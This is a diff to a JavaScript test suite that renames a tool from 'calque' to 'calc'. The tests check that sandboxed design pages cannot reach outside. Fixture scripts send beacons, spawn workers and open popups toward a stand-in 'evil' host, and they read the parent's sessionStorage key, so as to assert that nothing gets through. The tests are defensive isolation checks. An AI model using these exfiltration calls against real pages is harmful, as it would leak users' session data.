@@ -2,7 +2,7 @@ import assert from 'node:assert/strict';
 import { readFile } from 'node:fs/promises';
 import { join } from 'node:path';
 import { test } from 'node:test';
-import { add, calque, foreign, project } from '../helpers.ts';
+import { add, calc, foreign, project } from '../helpers.ts';
 import { alone, boxOf, open, outside, rest, wordsIn } from './helpers.ts';
 
 /** Everything a page's script could try, to reach somebody else or the canvas. */
@@ -16,7 +16,7 @@ const attempt = async (name, does) => { try { said.push(name + ':' + await does(
   await attempt('beacon', () => navigator.sendBeacon('${evil}/beacon', 'x') && 'sent');
   await attempt('app', async () => (await fetch('${app}/api/canvas')).status);
   await attempt('parent', () => parent.document.title);
-  await attempt('key', () => parent.sessionStorage.getItem('calque'));
+  await attempt('key', () => parent.sessionStorage.getItem('calc'));
   await attempt('rtc', () => typeof RTCPeerConnection === 'undefined' ? 'no' : 'yes');
   await attempt('worker', () => { new Worker('${evil}/worker'); return 'made'; });
   await attempt('popup', () => window.open('${evil}/popup') ? 'yes' : 'no');
@@ -116,7 +116,7 @@ test('a click on a link in a page with its scripts off does not connect either',
   const all = 'style="position:fixed;inset:0;width:100%;height:100%;border:0"';
   const design = await foreign({
     'screens/a/index.html': `<!doctype html><a target="_blank" href="${evil.url}" ${all}>out</a>`,
-    // Without scripts at all, Calque's own neither.
+    // Without scripts at all, Calc's own neither.
     'screens/b/index.html': `<!doctype html><p>framed</p><iframe sandbox src="../a/" ${all}></iframe>`,
   });
   const { page } = await open(t, design);
@@ -151,11 +151,11 @@ test('look takes the picture of a page, and its browser reaches nobody', async (
     'screens/a/screen.json': '{"size":"300x200"}',
     'screens/b/index.html': '<!doctype html><body style="margin:0;height:3000px;background:red">',
   });
-  const first = await calque(design, ['look', 'a']);
+  const first = await calc(design, ['look', 'a']);
   assert.equal(first.code, 0, first.err);
-  const seen = await calque(design, ['look', 'b', '--size', 'phone,120x90', '--full']);
+  const seen = await calc(design, ['look', 'b', '--size', 'phone,120x90', '--full']);
   assert.equal(seen.code, 0, seen.err);
-  const png = await readFile(join(design, '.calque/looks/b-390x844.png'));
+  const png = await readFile(join(design, '.calc/looks/b-390x844.png'));
   assert.equal(png.toString('latin1', 1, 4), 'PNG');
   assert.deepEqual([png.readUInt32BE(16), png.readUInt32BE(20)], [390, 3000]);
   assert.deepEqual(evil.seen, []);
